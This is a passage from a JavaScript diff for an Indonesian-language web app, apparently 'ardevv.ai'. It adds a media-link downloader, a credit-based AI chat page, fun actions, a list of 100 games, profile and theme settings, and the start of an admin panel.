+          return { title: j.title || 'Facebook Video', items: j.links.map((u, i) => ({ label: 'Video ' + (i + 1) + (j.quality?.[i] ? ' (' + j.quality[i] + ')' : ''), url: u, type: 'video' })) };
+        }
+      }
+    } catch (e) {}
+    throw new Error('Facebook downloader butuh akses. Coba link publik (bukan private group).');
+  }
+  if (platform === 'spotify') {
+    // Spotify — use Spotify oEmbed for metadata, and offer a Spotify-to-MP3 via songlink
+    const oembed = 'https://open.spotify.com/oembed?url=' + encodeURIComponent(url);
+    const r = await fetch(oembed);
+    if (!r.ok) throw new Error('Spotify oEmbed HTTP ' + r.status);
+    const j = await r.json();
+    const out = { title: j.title || 'Spotify Track', author: j.author_name || '', cover: j.thumbnail_url, items: [] };
+    // Use song.link to find other platforms
+    try {
+      const sl = await fetch('https://api.song.link/v1-alpha.1/links?url=' + encodeURIComponent(url));
+      if (sl.ok) {
+        const sj = await sl.json();
+        const links = sj.linksByPlatform || {};
+        for (const key of Object.keys(links)) {
+          const l = links[key];
+          out.items.push({ label: 'Buka di ' + (l.platform || key), url: l.url, type: 'external' });
+        }
+      }
+    } catch (e) {}
+    if (out.items.length === 0) throw new Error('Spotify butuh API eksternal. Coba link publik atau buka di song.link');
+    return out;
+  }
+  if (platform === 'youtube') {
+    // Use noembed / cobalt-like fallback
+    const api = 'https://www.youtube.com/oembed?url=' + encodeURIComponent(url) + '&format=json';
+    const r = await fetch(api);
+    if (!r.ok) throw new Error('YouTube oEmbed gagal');
+    const j = await r.json();
+    return {
+      title: j.title || 'YouTube Video',
+      author: j.author_name || '',
+      cover: j.thumbnail_url,
+      items: [
+        { label: 'Buka di YouTube', url: url, type: 'external' },
+        { label: 'Coba via cobalt.tools', url: 'https://cobalt.tools/?url=' + encodeURIComponent(url), type: 'external' }
+      ]
+    };
+  }
+  if (platform === 'twitter') {
+    const api = 'https://publish.twitter.com/oembed?url=' + encodeURIComponent(url);
+    const r = await fetch(api);
+    if (!r.ok) throw new Error('Twitter oEmbed gagal');
+    const j = await r.json();
+    return { title: 'Twitter/X Post', author: j.author_name || '', items: [{ label: 'Buka di Twitter/X', url: url, type: 'external' }] };
+  }
+  if (platform === 'pinterest') {
+    const api = 'https://www.pinterest.com/oembed.json?url=' + encodeURIComponent(url);
+    const r = await fetch(api);
+    if (!r.ok) throw new Error('Pinterest oEmbed gagal');
+    const j = await r.json();
+    return { title: j.title || 'Pinterest Pin', cover: j.thumbnail_url, items: [{ label: 'Unduh gambar', url: j.thumbnail_url, type: 'image' }] };
+  }
+  // Direct link
+  return { title: 'Direct File', items: [{ label: 'Unduh', url: url, type: 'auto' }] };
+}
+
+function renderDlResult(data, platform) {
+  const el = document.getElementById('dl-result');
+  let html = `<div class="card"><div class="card-title">✓ ${escapeHtml(data.title || 'Hasil')} ${data.author ? '· ' + escapeHtml(data.author) : ''}</div>`;
+  if (data.cover) html += `<img src="${escapeAttr(data.cover)}" style="max-width:100%;max-height:260px;border-radius:12px;margin-bottom:12px;" />`;
+  html += '<div>';
+  data.items.forEach((item, i) => {
+    html += `<div class="result-card">
+      <div style="font-weight:700;margin-bottom:8px;">${escapeHtml(item.label)}</div>
+      <div class="text-sm text-dim" style="word-break:break-all;font-family:var(--mono);font-size:11px;margin-bottom:8px;">${escapeHtml(item.url)}</div>
+      <div class="dl-action">
+        <button class="btn btn-solid btn-sm" onclick="window.__dlFetchAndSave('${escapeAttr(item.url)}','${escapeAttr((data.title || 'file').slice(0,30).replace(/[^a-zA-Z0-9_-]/g,'_'))}','${item.type}')">↓ Unduh</button>
+        <a class="btn btn-sm" href="${escapeAttr(item.url)}" target="_blank">↗ Buka</a>
+      </div>
+    </div>`;
+  });
+  html += '</div></div>';
+  el.innerHTML = html;
+}
+
+window.__dlFetchAndSave = async function(url, nameBase, type) {
+  toast('Mengunduh...', 'info', 1500);
+  try {
+    let blob;
+    try {
+      const r = await fetch(url, { mode: 'cors' });
+      if (!r.ok) throw new Error('HTTP ' + r.status);
+      blob = await r.blob();
+    } catch (e) {
+      const proxy = 'https://api.allorigins.win/raw?url=' + encodeURIComponent(url);
+      const r2 = await fetch(proxy);
+      if (!r2.ok) throw new Error('Proxy ' + r2.status);
+      blob = await r2.blob();
+    }
+    const ext = blob.type.includes('video') ? 'mp4' : blob.type.includes('audio') ? 'mp3' : blob.type.includes('image') ? (blob.type.includes('png') ? 'png' : 'jpg') : 'bin';
+    const fileName = nameBase + '_' + Date.now() + '.' + ext;
+    const dlUrl = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = dlUrl; a.download = fileName;
+    document.body.appendChild(a); a.click(); a.remove();
+    URL.revokeObjectURL(dlUrl);
+    toast('Berhasil: ' + fileName, 'success');
+  } catch (e) {
+    toast('Gagal unduh file: ' + (e.message || e) + '. Coba tombol "Buka" untuk manual.', 'error');
+  }
+};
+
+// ============ CHAT ============
+let chatHistory = [];
+function chatKey() { return 'wam_chat_' + currentUser.uid; }
+function loadChat() { try { chatHistory = JSON.parse(localStorage.getItem(chatKey()) || '[]'); } catch (e) { chatHistory = []; } }
+function saveChat() { try { localStorage.setItem(chatKey(), JSON.stringify(chatHistory.slice(-50))); } catch (e) {} }
+function renderChat() {
+  loadChat();
+  return `
+    <div class="card" style="display:flex;flex-direction:column;min-height:70vh;">
+      <div class="card-title">💬 Chat AI <span class="text-dim text-sm" style="font-weight:400;">(1 kredit / pesan)</span></div>
+      <div id="chat-messages" style="flex:1;overflow-y:auto;padding:8px 0;min-height:400px;max-height:60vh;">
+        ${chatHistory.length === 0 ? '<div style="text-align:center;padding:40px 20px;color:var(--dim);"><div style="font-size:40px;margin-bottom:12px;">◈</div><p class="text-sm">Mulai percakapan. Kode muncul terpisah dengan tombol Salin & Unduh.</p></div>' : chatHistory.map(renderChatMsg).join('')}
+      </div>
+      <div style="border-top:1px solid var(--border);padding-top:16px;margin-top:12px;">
+        <textarea id="chat-input" placeholder="Tulis pesan... (Ctrl+Enter kirim)" style="min-height:80px;"></textarea>
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-top:10px;">
+          <span class="text-sm text-dim">Kredit: <b style="color:var(--accent);">${userProfile?.credits ?? 0}</b></span>
+          <div class="flex gap-2"><button class="btn btn-sm" onclick="window.__clearChat()">Bersihkan</button><button class="btn btn-solid" onclick="window.__sendChat()">Kirim →</button></div>
+        </div>
+      </div>
+    </div>`;
+}
+function renderChatMsg(msg) {
+  if (msg.role === 'user') return `<div class="chat-msg user">${escapeHtml(msg.content)}</div>`;
+  const text = msg.content || '';
+  const re = /```([a-zA-Z0-9_+-]*)\n([\s\S]*?)```/g;
+  const parts = []; let lastIdx = 0, m;
+  while ((m = re.exec(text)) !== null) {
+    if (m.index > lastIdx) { const b = text.slice(lastIdx, m.index).trim(); if (b) parts.push({ type: 'text', content: b }); }
+    parts.push({ type: 'code', lang: m[1] || 'text', code: m[2] });
+    lastIdx = re.lastIndex;
+  }
+  if (lastIdx < text.length) { const t = text.slice(lastIdx).trim(); if (t) parts.push({ type: 'text', content: t }); }
+  const rendered = parts.map((p, i) => {
+    if (p.type === 'text') return `<div style="white-space:pre-wrap;">${escapeHtml(p.content)}</div>`;
+    const codeId = 'code_' + msg.id + '_' + i;
+    return `<div class="code-block"><div class="code-header"><span>${escapeHtml(p.lang)}</span><div class="code-actions"><button class="btn btn-sm" onclick="window.__copyCode('${codeId}')">Salin</button><button class="btn btn-sm" onclick="window.__downloadCode('${codeId}','${escapeAttr(p.lang)}')">Unduh</button></div></div><pre id="${codeId}">${escapeHtml(p.code)}</pre></div>`;
+  }).join('');
+  return `<div class="chat-msg ai"><div class="chat-label">AI</div>${rendered || '<div class="text-dim text-sm">(kosong)</div>'}</div>`;
+}
+window.__copyCode = function(id) { const el = document.getElementById(id); if (!el) return; const t = el.textContent; if (navigator.clipboard) navigator.clipboard.writeText(t).then(() => toast('Disalin', 'success')); };
+window.__downloadCode = function(id, lang) { const el = document.getElementById(id); if (!el) return; const ext = { javascript:'js',js:'js',python:'py',py:'py',html:'html',css:'css',json:'json',bash:'sh',sh:'sh',sql:'sql',typescript:'ts',ts:'ts' }[lang] || 'txt'; const b = new Blob([el.textContent], { type: 'text/plain' }); const u = URL.createObjectURL(b); const a = document.createElement('a'); a.href = u; a.download = 'code_' + Date.now() + '.' + ext; document.body.appendChild(a); a.click(); a.remove(); URL.revokeObjectURL(u); toast('Diunduh: code.' + ext, 'success'); };
+window.__clearChat = function() { if (!confirm('Bersihkan chat?')) return; chatHistory = []; saveChat(); render(); };
+window.__sendChat = async function() {
+  const input = document.getElementById('chat-input'); const text = input.value.trim();
+  if (!text) return;
+  if ((userProfile?.credits ?? 0) < MENU_COSTS.chat) return toast('Kredit habis!', 'error');
+  chatHistory.push({ id: 'm_' + Date.now(), role: 'user', content: text });
+  input.value = ''; saveChat(); render();
+  const msgs = document.getElementById('chat-messages'); if (msgs) msgs.scrollTop = msgs.scrollHeight;
+  const dr = await debit('chat', 'chat_send');
+  if (!dr.ok) return toast('Kredit habis', 'error');
+  try {
+    const reply = await callAIChat(chatHistory);
+    chatHistory.push({ id: 'm_' + Date.now() + '_ai', role: 'ai', content: reply });
+    saveChat(); render();
+    const msgs2 = document.getElementById('chat-messages'); if (msgs2) msgs2.scrollTop = msgs2.scrollHeight;
+  } catch (e) {
+    await refund('chat', 'chat_send');
+    chatHistory.push({ id: 'm_' + Date.now() + '_err', role: 'ai', content: '⚠️ Gagal. Kredit dikembalikan.\n\nError: ' + (e.message || e) });
+    saveChat(); render(); toast('Gagal. Kredit dikembalikan.', 'error');
+  }
+};
+async function callAIChat(history) {
+  const messages = history.map(m => ({ role: m.role === 'ai' ? 'assistant' : 'user', content: m.content }));
+  const sys = { role: 'system', content: 'You are a helpful AI assistant. When the user asks for code, wrap each code snippet in fenced code blocks with a language tag (```python\\n...\\n```). Answer in Indonesian or English.' };
+  const res = await fetch('https://text.pollinations.ai/openai', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ model: 'openai', messages: [sys, ...messages], temperature: 0.7 }) });
+  if (!res.ok) throw new Error('HTTP ' + res.status);
+  const data = await res.json();
+  const c = data?.choices?.[0]?.message?.content;
+  if (!c) throw new Error('Empty response');
+  return c;
+}
+
+// ============ FUN ============
+const FUN_ITEMS = [
+  { id: 'quote', label: 'Quote Acak', desc: 'Kutipan motivasi' },
+  { id: 'joke', label: 'Jokes', desc: 'Candaan receh' },
+  { id: 'fact', label: 'Fakta Unik', desc: 'Fakta menarik' },
+  { id: 'pick', label: 'Random Pick', desc: 'Pilih satu dari daftar' },
+  { id: 'dice', label: 'Dadu', desc: 'Lempar dadu' },
+  { id: 'coin', label: 'Koin', desc: 'Kepala / ekor' }
+];
+function renderFun() {
+  return `
+    <div class="card">
+      <div class="card-title">★ Fun Zone <span class="text-dim text-sm" style="font-weight:400;">(1 kredit / aksi)</span></div>
+      <div class="grid grid-2 mt-2">
+        ${FUN_ITEMS.map(f => `<div class="card" style="padding:14px;"><div style="font-weight:700;margin-bottom:6px;">${f.label}</div><div class="text-dim text-sm" style="margin-bottom:12px;">${f.desc}</div><button class="btn btn-solid btn-sm" onclick="window.__funRun('${f.id}')">Jalankan</button></div>`).join('')}
+      </div>
+      <div id="fun-output" class="mt-3"></div>
+      <div class="text-sm text-dim mt-3">Kredit: <b style="color:var(--accent);">${userProfile?.credits ?? 0}</b></div>
+    </div>`;
+}
+const FUN_DATA = {
+  quotes: ['Hidup adalah 10% apa yang terjadi, 90% bagaimana kamu meresponnya.', 'Sukses adalah kemampuan melangkah dari kegagalan ke kegagalan tanpa kehilangan antusiasme.', 'Cara terbaik memprediksi masa depan adalah menciptakannya.', 'Kesalahan terbesar bukan gagal, tapi tidak mencoba.', 'Waktu adalah guru terbaik.'],
+  jokes: ['Kenapa programmer suka kopi? Karena Java.', 'Apa bedanya bug dan fitur? Dokumentasi.', 'Ada 10 jenis orang: yang paham biner dan yang tidak.', 'Kenapa komputer kedinginan? Jendelanya terbuka terus.', 'It works on my machine.'],
+  facts: ['Lebah bisa mengenali wajah manusia.', 'Hari di Venus lebih panjang dari tahunnya.', 'Bambu tumbuh 90 cm/hari.', 'Pisang adalah beri, stroberi bukan.', 'Gurita punya tiga jantung.']
+};
+window.__funRun = async function(id) {
+  const out = document.getElementById('fun-output');
+  if ((userProfile?.credits ?? 0) < MENU_COSTS.fun) return toast('Kredit habis!', 'error');
+  if (id === 'pick') {
+    out.innerHTML = `<div class="card"><label>Pilihan (pisahkan koma)</label><input id="fun-pick-list" type="text" placeholder="apel, jeruk, mangga" /><button class="btn btn-solid btn-sm mt-2" onclick="window.__funRunPick()">Pilih</button></div>`;
+    return;
+  }
+  const dr = await debit('fun', 'fun_' + id);
+  if (!dr.ok) return toast('Kredit habis', 'error');
+  let result = '';
+  if (id === 'quote') result = '💭 ' + FUN_DATA.quotes[Math.floor(Math.random() * FUN_DATA.quotes.length)];
+  else if (id === 'joke') result = '😄 ' + FUN_DATA.jokes[Math.floor(Math.random() * FUN_DATA.jokes.length)];
+  else if (id === 'fact') result = '🔍 ' + FUN_DATA.facts[Math.floor(Math.random() * FUN_DATA.facts.length)];
+  else if (id === 'dice') { const d1 = 1 + Math.floor(Math.random() * 6), d2 = 1 + Math.floor(Math.random() * 6); result = `🎲 ${d1} + ${d2} = <b>${d1 + d2}</b>`; }
+  else if (id === 'coin') result = Math.random() < 0.5 ? '🪙 <b>KEPALA</b>' : '🪙 <b>EKOR</b>';
+  out.innerHTML = `<div class="card" style="background:var(--panel2);"><div style="font-size:16px;line-height:1.6;">${result}</div></div>`;
+};
+window.__funRunPick = async function() {
+  const listStr = document.getElementById('fun-pick-list').value.trim();
+  if (!listStr) return toast('Isi dulu', 'error');
+  const items = listStr.split(',').map(s => s.trim()).filter(Boolean);
+  if (items.length < 2) return toast('Min 2 pilihan', 'error');
+  if ((userProfile?.credits ?? 0) < MENU_COSTS.fun) return toast('Kredit habis!', 'error');
+  const dr = await debit('fun', 'fun_pick'); if (!dr.ok) return toast('Kredit habis', 'error');
+  const pick = items[Math.floor(Math.random() * items.length)];
+  document.getElementById('fun-output').innerHTML = `<div class="card" style="background:var(--panel2);"><div style="font-size:16px;">🎯 Terpilih: <b>${escapeHtml(pick)}</b></div></div>`;
+};
+
+// ============ GAMES (100+) ============
+const GAME_LIST = [
+  { id: 'g1', name: 'Tebak Angka', icon: '🎯', kind: 'guess' },
+  { id: 'g2', name: 'Batu Gunting Kertas', icon: '✊', kind: 'rps' },
+  { id: 'g3', name: 'Kuis Matematika', icon: '🧮', kind: 'math' },
+  { id: 'g4', name: 'Hangman Mini', icon: '🪢', kind: 'hangman' },
+  { id: 'g5', name: 'Tic Tac Toe', icon: '❌', kind: 'ttt' },
+  { id: 'g6', name: 'Simon Says', icon: '🎵', kind: 'simon' },
+  { id: 'g7', name: 'Refleks Test', icon: '⚡', kind: 'reflex' },
+  { id: 'g8', name: 'Word Scramble', icon: '🔤', kind: 'scramble' },
+  { id: 'g9', name: 'Memory Card', icon: '🃏', kind: 'memory' },
+  { id: 'g10', name: 'Dadu Challenge', icon: '🎲', kind: 'dice' },
+  { id: 'g11', name: 'Koin Toss', icon: '🪙', kind: 'coin' },
+  { id: 'g12', name: 'Kuis Bendera', icon: '🏴', kind: 'flagquiz' },
+  { id: 'g13', name: 'Tebak Hewan', icon: '🐾', kind: 'animalquiz' },
+  { id: 'g14', name: 'Kuis Ibukota', icon: '🌏', kind: 'capitalquiz' },
+  { id: 'g15', name: 'Tebak Warna', icon: '🎨', kind: 'colorquiz' },
+  { id: 'g16', name: 'Kuis Programming', icon: '💻', kind: 'progquiz' },
+  { id: 'g17', name: 'Kuis Sejarah', icon: '📜', kind: 'histquiz' },
+  { id: 'g18', name: 'Kuis Sains', icon: '🔬', kind: 'sciencequiz' },
+  { id: 'g19', name: 'Number Sequence', icon: '🔢', kind: 'sequence' },
+  { id: 'g20', name: 'Odd One Out', icon: '🔍', kind: 'oddone' },
+  { id: 'g21', name: 'Word Chain', icon: '🔗', kind: 'wordchain' },
+  { id: 'g22', name: 'Typing Speed', icon: '⌨️', kind: 'typing' },
+  { id: 'g23', name: 'Kuis Film', icon: '🎬', kind: 'moviequiz' },
+  { id: 'g24', name: 'Kuis Musik', icon: '🎤', kind: 'musicquiz' },
+  { id: 'g25', name: 'Tebak Emoji', icon: '😀', kind: 'emojiquiz' },
+  { id: 'g26', name: 'Kuis Geografi', icon: '🗺️', kind: 'geoquiz' },
+  { id: 'g27', name: 'Kuis Olahraga', icon: '⚽', kind: 'sportquiz' },
+  { id: 'g28', name: 'Kuis Makanan', icon: '🍔', kind: 'foodquiz' },
+  { id: 'g29', name: 'True/False', icon: '✅', kind: 'truefalse' },
+  { id: 'g30', name: 'Kuis Bahasa', icon: '🗣️', kind: 'langquiz' },
+  { id: 'g31', name: 'Tebak Suara', icon: '🔊', kind: 'soundquiz' },
+  { id: 'g32', name: 'Reaction Color', icon: '🌈', kind: 'reactioncolor' },
+  { id: 'g33', name: 'Aim Trainer', icon: '🎯', kind: 'aim' },
+  { id: 'g34', name: 'Click Speed', icon: '👆', kind: 'clickspeed' },
+  { id: 'g35', name: 'Kuis Astronomi', icon: '🌟', kind: 'spacequiz' },
+  { id: 'g36', name: 'Kuis Matematika Sulit', icon: '➗', kind: 'hardmath' },
+  { id: 'g37', name: 'Kuis Bulan', icon: '📅', kind: 'monthquiz' },
+  { id: 'g38', name: 'Kuis Hari', icon: '📆', kind: 'dayquiz' },
+  { id: 'g39', name: 'Kuis Simbol', icon: '♾️', kind: 'symbolquiz' },
+  { id: 'g40', name: 'Kuis Alat Musik', icon: '🎸', kind: 'instrumentquiz' },
+  { id: 'g41', name: 'Tebak Nama Kota', icon: '🏙️', kind: 'cityquiz' },
+  { id: 'g42', name: 'Kuis Buah', icon: '🍎', kind: 'fruitquiz' },
+  { id: 'g43', name: 'Kuis Sayur', icon: '🥕', kind: 'vegquiz' },
+  { id: 'g44', name: 'Kuis Benda', icon: '🔧', kind: 'objectquiz' },
+  { id: 'g45', name: 'Kuis Warna RGB', icon: '🎨', kind: 'rgbquiz' },
+  { id: 'g46', name: 'Kuis Pemrograman Lanjut', icon: '👨‍💻', kind: 'progquiz2' },
+  { id: 'g47', name: 'Kuis Alkohol', icon: '🍺', kind: 'skip' },
+  { id: 'g48', name: 'Kuis Misteri', icon: '🕵️', kind: 'mystery' },
+  { id: 'g49', name: 'Riddle Time', icon: '🧩', kind: 'riddle' },
+  { id: 'g50', name: 'Kuis Teknologi', icon: '📱', kind: 'techquiz' },
+  { id: 'g51', name: 'Kuis AI', icon: '🤖', kind: 'aiquiz' },
+  { id: 'g52', name: 'Kuis Vitamin', icon: '💊', kind: 'skip' },
+  { id: 'g53', name: 'Kuis Planet', icon: '🪐', kind: 'planetquiz' },
+  { id: 'g54', name: 'Kuis Bunga', icon: '🌻', kind: 'flowerquiz' },
+  { id: 'g55', name: 'Kuis Transportasi', icon: '🚗', kind: 'transportquiz' },
+  { id: 'g56', name: 'Kuis Profesi', icon: '👨‍🔧', kind: 'professionquiz' },
+  { id: 'g57', name: 'Kuis Agama', icon: '🕌', kind: 'skip' },
+  { id: 'g58', name: 'Kuis Matematika Cepat', icon: '⚡', kind: 'fastmath' },
+  { id: 'g59', name: 'Kuis Angka Romawi', icon: 'Ⅰ', kind: 'roman' },
+  { id: 'g60', name: 'Kuis Biner', icon: '01', kind: 'binary' },
+  { id: 'g61', name: 'Kuis Hex', icon: '0x', kind: 'hexquiz' },
+  { id: 'g62', name: 'Kuis Bahasa Inggris', icon: '🇬🇧', kind: 'engquiz' },
+  { id: 'g63', name: 'Kuis Sinonim', icon: '📖', kind: 'synonym' },
+  { id: 'g64', name: 'Kuis Antonim', icon: '📚', kind: 'antonym' },
+  { id: 'g65', name: 'Kuis Peribahasa', icon: '💬', kind: 'proverb' },
+  { id: 'g66', name: 'Kuis Musik Klasik', icon: '🎻', kind: 'classical' },
+  { id: 'g67', name: 'Kuis Anime', icon: '🌸', kind: 'animequiz' },
+  { id: 'g68', name: 'Kuis Game', icon: '🎮', kind: 'gamequiz' },
+  { id: 'g69', name: 'Kuis Sosmed', icon: '📱', kind: 'socialquiz' },
+  { id: 'g70', name: 'Kuis Meme', icon: '😂', kind: 'memequiz' },
+  { id: 'g71', name: 'Kuis Motivasi', icon: '💪', kind: 'motivquiz' },
+  { id: 'g72', name: 'Kuis Zodiac', icon: '♈', kind: 'zodiac' },
+  { id: 'g73', name: 'Kuis Kucing', icon: '🐱', kind: 'catquiz' },
+  { id: 'g74', name: 'Kuis Anjing', icon: '🐶', kind: 'dogquiz' },
+  { id: 'g75', name: 'Kuis Dinosaurus', icon: '🦕', kind: 'dinoquiz' },
+  { id: 'g76', name: 'Kuis Bug', icon: '🦋', kind: 'bugquiz' },
+  { id: 'g77', name: 'Kuis Ikan', icon: '🐟', kind: 'fishquiz' },
+  { id: 'g78', name: 'Kuis Burung', icon: '🦅', kind: 'birdquiz' },
+  { id: 'g79', name: 'Kuis Pohon', icon: '🌳', kind: 'treequiz' },
+  { id: 'g80', name: 'Kuis Alat Dapur', icon: '🍳', kind: 'kitchenquiz' },
+  { id: 'g81', name: 'Kuis Olahraga Ekstrem', icon: '🏄', kind: 'extremequiz' },
+  { id: 'g82', name: 'Kuis Bahasa Jepang', icon: '🇯🇵', kind: 'jpquiz' },
+  { id: 'g83', name: 'Kuis Bahasa Korea', icon: '🇰🇷', kind: 'krquiz' },
+  { id: 'g84', name: 'Kuis Bahasa Arab', icon: '🇸🇦', kind: 'arquiz' },
+  { id: 'g85', name: 'Kuis Bahasa Mandarin', icon: '🇨🇳', kind: 'cnquiz' },
+  { id: 'g86', name: 'Kuis Angka Prima', icon: '#️⃣', kind: 'primequiz' },
+  { id: 'g87', name: 'Kuis Jam', icon: '🕐', kind: 'clockquiz' },
+  { id: 'g88', name: 'Kuis Kalender', icon: '🗓️', kind: 'calendarquiz' },
+  { id: 'g89', name: 'Kuis Suhu', icon: '🌡️', kind: 'tempquiz' },
+  { id: 'g90', name: 'Kuis Berat', icon: '⚖️', kind: 'weightquiz' },
+  { id: 'g91', name: 'Kuis Panjang', icon: '📏', kind: 'lengthquiz' },
+  { id: 'g92', name: 'Kuis Volume', icon: '🧪', kind: 'volquiz' },
+  { id: 'g93', name: 'Kuis Kecepatan', icon: '💨', kind: 'speedquiz' },
+  { id: 'g94', name: 'Kuis Waktu', icon: '⏰', kind: 'timequiz' },
+  { id: 'g95', name: 'Kuis Uang', icon: '💰', kind: 'moneyquiz' },
+  { id: 'g96', name: 'Kuis Saham', icon: '📈', kind: 'skip' },
+  { id: 'g97', name: 'Kuis Coding Dasar', icon: '⌨️', kind: 'codequiz' },
+  { id: 'g98', name: 'Kuis Algoritma', icon: '🧠', kind: 'algoquiz' },
+  { id: 'g99', name: 'Kuis Database', icon: '🗄️', kind: 'dbquiz' },
+  { id: 'g100', name: 'Kuis Networking', icon: '🌐', kind: 'netquiz' }
+];
+
+let currentGame = null;
+let gameState = {};
+
+function renderGame() {
+  if (currentGame) return renderGameView();
+  return `
+    <div class="card">
+      <div class="card-title">🎮 Game Zone <span class="text-dim text-sm" style="font-weight:400;">(gratis · 100 game)</span></div>
+      <input class="search-input mt-2" id="game-search" placeholder="🔍 Cari game..." oninput="window.__filterGames()" />
+      <div id="games-grid" class="games-grid mt-3">
+        ${GAME_LIST.map(g => `<div class="game-tile" onclick="window.__openGame('${g.id}')" data-name="${escapeHtml(g.name.toLowerCase())}"><div class="ico">${g.icon}</div><div class="name">${escapeHtml(g.name)}</div></div>`).join('')}
+      </div>
+    </div>`;
+}
+window.__filterGames = function() {
+  const q = document.getElementById('game-search').value.toLowerCase();
+  document.querySelectorAll('#games-grid .game-tile').forEach(el => {
+    el.style.display = el.dataset.name.includes(q) ? '' : 'none';
+  });
+};
+window.__openGame = function(id) {
+  currentGame = id;
+  const g = GAME_LIST.find(x => x.id === id);
+  gameState = { game: g };
+  render();
+};
+window.__exitGame = function() { currentGame = null; render(); };
+
+function renderGameView() {
+  const g = gameState.game;
+  if (!g) { currentGame = null; return renderGame(); }
+  return `
+    <div class="card">
+      <div class="game-header">
+        <div class="card-title" style="margin-bottom:0;">${g.icon} ${escapeHtml(g.name)}</div>
+        <button class="btn btn-sm" onclick="window.__exitGame()">← Kembali</button>
+      </div>
+      <div class="game-frame" id="game-frame"></div>
+    </div>`;
+}
+
+// ============ PORTFOLIO ============
+function renderPortfolio() {
+  const name = userProfile?.name || 'User';
+  const initials = name.slice(0, 2).toUpperCase();
+  const photo = userProfile?.photoURL;
+  return `
+    <div class="card port-hero">
+      <div class="avatar-lg">${photo ? `<img src="${escapeAttr(photo)}" />` : initials}</div>
+      <h2>${escapeHtml(name)}</h2>
+      <p>${escapeHtml(userProfile?.email || '')}</p>
+      <p class="text-dim text-sm mt-1">${userProfile?.role === 'admin' ? 'Admin' : 'Member'} · Bergabung ${new Date(userProfile?.createdAt || Date.now()).toLocaleDateString('id-ID')}</p>
+      <div class="mt-2">
+        <span class="skill-tag">ardevv.ai User</span>
+        <span class="skill-tag">AI Enthusiast</span>
+      </div>
+    </div>
+    <div class="card">
+      <div class="card-title">📊 Ringkasan Aktivitas</div>
+      <div class="grid grid-3">
+        <div class="stat-card"><div class="stat-value">${userProfile?.credits ?? 0}</div><div class="stat-label">Kredit</div></div>
+        <div class="stat-card"><div class="stat-value">${usages.filter(u => u.userId === currentUser.uid).length}</div><div class="stat-label">Total Aksi</div></div>
+        <div class="stat-card"><div class="stat-value">${new Set(usages.filter(u => u.userId === currentUser.uid).map(u => u.menu)).size}</div><div class="stat-label">Menu Dipakai</div></div>
+      </div>
+    </div>`;
+}
+
+// ============ SETTINGS ============
+function renderSettings() {
+  const cur = userProfile?.theme || 'default';
+  const wp = userProfile?.wallpaper || '';
+  return `
+    <div class="card">
+      <div class="card-title">🎨 Tema</div>
+      <div class="theme-grid mt-2">
+        ${THEMES.map(t => `
+          <div class="theme-card ${cur === t.id ? 'active' : ''}" onclick="window.__setTheme('${t.id}')">
+            <div class="preview">${t.preview.map(c => `<div style="background:${c};"></div>`).join('')}</div>
+            <div style="font-weight:700;font-size:14px;">${t.label}</div>
+            <div class="text-dim text-sm">${t.desc}</div>
+          </div>`).join('')}
+      </div>
+    </div>
+    <div class="card">
+      <div class="card-title">🖼 Wallpaper Latar</div>
+      <p class="text-dim text-sm mt-1">Upload foto dari galeri untuk jadi latar belakang. Tersimpan di akun.</p>
+      <div class="grid grid-2 mt-2">
+        <div>
+          <div class="upload-zone" onclick="document.getElementById('wp-upload').click()">
+            <div style="font-size:32px;">📷</div>
+            <div class="text-sm mt-1">Klik untuk pilih foto</div>
+          </div>
+          <input id="wp-upload" type="file" accept="image/*" style="display:none;" onchange="window.__handleWallpaper(event)" />
+        </div>
+        <div>
+          ${wp ? `<div class="wallpaper-preview" style="background-image:url('${escapeAttr(wp)}');"></div>
+            <button class="btn btn-sm mt-2" onclick="window.__removeWallpaper()">🗑 Hapus Wallpaper</button>` : '<div class="text-dim text-sm">Belum ada wallpaper.</div>'}
+        </div>
+      </div>
+    </div>
+    <div class="card">
+      <div class="card-title">👤 Akun</div>
+      <div class="mt-2"><label>Nama</label><input id="set-name" type="text" value="${escapeAttr(userProfile?.name || '')}" /></div>
+      <div class="mt-2"><label>Email</label><input type="email" value="${escapeAttr(userProfile?.email || '')}" disabled /></div>
+      <div class="mt-2"><label>Kredit</label><div style="font-size:20px;font-weight:700;color:var(--accent);">${userProfile?.credits ?? 0} kredit</div></div>
+      <button class="btn btn-solid mt-3" onclick="window.__saveName()">💾 Simpan Nama</button>
+    </div>`;
+}
+window.__setTheme = async function(id) { await setUserTheme(id); toast('Tema: ' + id, 'success'); render(); };
+window.__handleWallpaper = function(ev) {
+  const file = ev.target.files?.[0]; if (!file) return;
+  if (file.size > 3 * 1024 * 1024) return toast('Foto maks 3 MB', 'error');
+  const reader = new FileReader();
+  reader.onload = async (e) => {
+    const dataUrl = e.target.result;
+    // Compress via canvas
+    const img = new Image();
+    img.onload = async () => {
+      const canvas = document.createElement('canvas');
+      const maxW = 1600;
+      const scale = Math.min(1, maxW / img.width);
+      canvas.width = img.width * scale; canvas.height = img.height * scale;
+      canvas.getContext('2d').drawImage(img, 0, 0, canvas.width, canvas.height);
+      const compressed = canvas.toDataURL('image/jpeg', 0.75);
+      await setUserWallpaper(compressed);
+      toast('Wallpaper dipasang', 'success');
+      render();
+    };
+    img.src = dataUrl;
+  };
+  reader.readAsDataURL(file);
+};
+window.__removeWallpaper = async function() {
+  await setUserWallpaper(null);
+  toast('Wallpaper dihapus', 'success');
+  render();
+};
+window.__saveName = async function() {
+  const name = document.getElementById('set-name').value.trim();
+  if (!name) return toast('Nama wajib diisi', 'error');
+  await update(ref(db, 'users/' + currentUser.uid), { name });
+  toast('Nama disimpan', 'success');
+};
+
+// ============ ADMIN ============
+let adminUsersUnsub = null;
+function renderAdmin() {
+  if (userProfile?.role !== 'admin') return '<div class="card"><div class="card-title">⛔ Akses Ditolak</div><p class="text-dim">Hanya admin.</p></div>';
+  return `
+    <div class="card">
+      <div class="card-title">⚡ Admin Panel</div>
+      <div id="admin-users-container"><div class="center" style="padding:24px;"><div class="spinner"></div></div></div>
+    </div>`;
+}
+function attachAdminListener() {
+  if (userProfile?.role !== 'admin') return;
+  const unsub = onValue(ref(db, 'users'), (snap) => {
+    const val = snap.val() || {};
+    const users = Object.entries(val).map(([id, u]) => ({ id, ...u }));
+    const c = document.getElementById('admin-users-container');
+    if (!c) return;
+    if (users.length === 0) { c.innerHTML = '<p class="text-dim">Belum ada user.</p>'; return; }
+    c.innerHTML = `
+      <div class="grid grid-4" style="margin-bottom:16px;">
